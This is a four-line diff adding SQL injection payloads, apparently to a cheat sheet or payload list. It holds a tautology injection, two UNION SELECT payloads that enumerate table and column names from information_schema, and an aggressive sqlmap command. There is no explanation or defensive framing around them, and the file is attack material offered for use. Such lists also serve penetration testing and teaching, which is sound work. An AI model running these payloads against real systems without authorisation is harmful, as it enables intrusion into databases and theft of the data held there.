@@ -1,0 +1,4 @@
+SELECT * FROM users WHERE id = 1' OR '1'='1
+1' UNION SELECT null, table_name FROM information_schema.tables#
+1' UNION SELECT null, column_name FROM information_schema.columns WHERE table_name='SCHEMATA
+sqlmap -l filename -all -level 3 -risk 3
